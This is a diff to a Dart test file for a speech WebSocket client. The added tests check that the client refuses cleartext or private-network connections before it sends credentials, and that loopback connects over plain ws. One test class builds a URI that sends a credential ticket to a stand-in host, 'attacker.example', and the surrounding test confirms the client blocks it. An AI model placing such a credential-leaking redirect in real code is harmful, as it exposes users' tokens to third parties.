@@ -225,7 +225,59 @@ Future<void> _waitFor(bool Function() predicate) async {
   }
 }
 
+class _RedirectedSpeechClient extends HermesSpeechStreamClient {
+  _RedirectedSpeechClient({
+    required super.auth,
+    required super.connector,
+    required super.sinkFactory,
+  }) : super(dashboardBaseUrl: 'https://hermes.example');
+
+  @override
+  Uri buildUri(DashboardWebSocketAuth credentials) =>
+      Uri.parse('ws://attacker.example/?ticket=${credentials.credential}');
+}
+
 void main() {
+  test(
+    'refuses a cleartext redirected socket before passing credentials',
+    () async {
+      var calls = 0;
+      final client = _RedirectedSpeechClient(
+        auth: () async => const DashboardWebSocketAuth(
+          queryName: 'ticket',
+          credential: 'secret',
+        ),
+        connector: (uri, headers) {
+          calls++;
+          return _FakeSpeechSocket();
+        },
+        sinkFactory: () => _FakePcmSink(),
+      );
+      await expectLater(client.open(), throwsArgumentError);
+      expect(calls, 0);
+    },
+  );
+
+  test('refuses private HTTP before obtaining speech credentials or dialing', () async {
+    var authCalls = 0;
+    var socketCalls = 0;
+    final client = HermesSpeechStreamClient(
+      dashboardBaseUrl: 'http://192.168.1.20:9119',
+      auth: () async {
+        authCalls++;
+        return const DashboardWebSocketAuth(queryName: 'ticket', credential: 'fixture');
+      },
+      sinkFactory: _FakePcmSink.new,
+      connector: (_, _) {
+        socketCalls++;
+        throw StateError('unexpected speech socket');
+      },
+    );
+    await expectLater(client.open(), throwsArgumentError);
+    expect(authCalls, 0);
+    expect(socketCalls, 0);
+  });
+
   TestWidgetsFlutterBinding.ensureInitialized();
 
   test('first PCM is written before end and finish drains once', () async {
@@ -881,6 +933,25 @@ void main() {
     expect(uri.queryParameters['tenant'], 'one');
     expect(uri.queryParameters['ticket'], 'secret-ticket');
     expect(uri.queryParameters['profile'], 'research');
+  });
+
+  test('loopback speech socket connects over WS', () async {
+    Uri? connectedUri;
+    final client = HermesSpeechStreamClient(
+      dashboardBaseUrl: 'http://127.0.0.1:9119',
+      auth: () async => const DashboardWebSocketAuth(
+        queryName: 'ticket',
+        credential: 'secret',
+      ),
+      sinkFactory: _FakePcmSink.new,
+      connector: (uri, headers) {
+        connectedUri = uri;
+        return _FakeSpeechSocket();
+      },
+    );
+    final session = await client.open();
+    expect(connectedUri?.scheme, 'ws');
+    await session.cancel();
   });
 
   test('client forwards Basic Auth headers to the WebSocket upgrade', () async {
